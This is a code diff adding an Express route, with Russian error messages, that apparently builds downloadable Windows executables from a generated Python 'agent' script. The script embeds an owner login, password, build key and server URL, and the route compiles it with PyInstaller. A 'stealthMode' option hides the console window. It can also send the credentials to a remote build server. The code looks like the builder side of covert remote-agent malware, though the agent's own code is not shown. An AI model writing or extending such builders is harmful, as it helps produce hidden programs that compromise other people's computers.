+  const baseUrl = String(serverUrl || defaultBase).trim().replace(/\/+$/, "");
+
+  const safeName = cleanKey.replace(/[<>:"/\\|?*]/g, "_").trim() || "build";
+  const exeName = `${safeName}.exe`;
+  const pyName = `${safeName}.py`;
+  const agentCode = buildAgentScript(ownerLogin, ownerPass, cleanKey, baseUrl);
+
+  if (downloadScriptOnly) {
+    res.setHeader("Content-Type", "text/x-python; charset=utf-8");
+    res.setHeader("Content-Disposition", `attachment; filename="${pyName}"`);
+    return res.status(200).send(agentCode);
+  }
+
+  const remoteBuilder = String(process.env.BUILD_SERVER_URL || "").trim().replace(/\/+$/, "");
+  if (remoteBuilder) {
+    try {
+      const r = await fetch(`${remoteBuilder}/api/build-exe`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          buildKey: cleanKey,
+          stealthMode,
+          accountLogin: ownerLogin,
+          accountPassword: ownerPass,
+          serverUrl: baseUrl
+        })
+      });
+      if (r.ok) {
+        const arrBuf = await r.arrayBuffer();
+        res.setHeader("Content-Type", "application/octet-stream");
+        res.setHeader("Content-Disposition", `attachment; filename="${exeName}"`);
+        return res.status(200).send(Buffer.from(arrBuf));
+      }
+    } catch (e) {}
+  }
+
+  fs.mkdirSync(BUILDS_DIR, { recursive: true });
+  const workDir = fs.mkdtempSync(path.join(os.tmpdir(), "exe-build-"));
+  const pyFile = path.join(workDir, `${safeName}.py`);
+  const buildDir = path.join(workDir, "build");
+  const builtExe = path.join(BUILDS_DIR, exeName);
+
+  try {
+    fs.writeFileSync(pyFile, agentCode, "utf8");
+    if (fs.existsSync(builtExe)) {
+      try {
+        fs.unlinkSync(builtExe);
+      } catch (e) {}
+    }
+
+    const pyInstallerArgs = [
+      "-m", "PyInstaller",
+      "--onefile",
+      ...(stealthMode !== false ? ["--noconsole"] : []),
+      "--clean",
+      "--distpath", BUILDS_DIR,
+      "--workpath", buildDir,
+      "--specpath", workDir,
+      pyFile
+    ];
+
+    const result = await runPyInstallerBuild(pyInstallerArgs, workDir);
+    if (!result.ok || !fs.existsSync(builtExe)) {
+      console.error("[BUILD-EXE ERROR]:", result.error);
+      return res.status(500).json({
+        ok: false,
+        error: result.error || "Не удалось собрать .exe через PyInstaller"
+      });
+    }
+
+    res.setHeader("Content-Type", "application/octet-stream");
+    return res.download(builtExe, exeName, (dlErr) => {
+      if (dlErr) {
+        console.error("[DOWNLOAD ERROR]:", dlErr.message);
+      }
+    });
+  } catch (e) {
+    console.error("[BUILD-EXE EXCEPTION]:", e);
+    return res.status(500).json({ ok: false, error: e.message || "Внутренняя ошибка сборки" });
+  } finally {
+    try {
+      fs.rmSync(workDir, { recursive: true, force: true });
+    } catch (e) {}
+  }
 });
 
 const PORT = process.env.PORT || 3000;
